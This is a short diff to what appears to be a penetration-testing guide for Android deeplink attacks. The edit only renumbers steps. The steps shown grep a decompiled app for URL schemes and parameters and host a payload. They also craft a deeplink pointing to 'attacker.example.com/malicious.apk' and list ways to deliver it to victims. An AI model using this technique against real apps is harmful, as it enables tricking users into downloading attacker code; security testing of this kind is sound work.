@@ -22,26 +22,26 @@ grep -r "targetapp://" target_decompiled/AndroidManifest.xml
 grep -n "android:scheme" target_decompiled/AndroidManifest.xml
 ```
 
-2. Identify URL-accepting parameters:
+1. Identify URL-accepting parameters:
 
 ```bash
 grep -rn "href" target_decompiled/smali/ --include="*.smali"
 grep -rn "getQueryParameter" target_decompiled/sources/ --include="*.java"
 ```
 
-3. Host payload:
+1. Host payload:
 
 ```bash
 python3 -m http.server 8080
 ```
 
-4. Craft deeplink:
+1. Craft deeplink:
 
 ```
 targetapp://video/?href=https://attacker.example.com/malicious.apk
 ```
 
-5. Deliver via HTML anchor, JavaScript redirect, SMS, or Android Intent.
+1. Deliver via HTML anchor, JavaScript redirect, SMS, or Android Intent.
 
 ## HTTP Examples
 
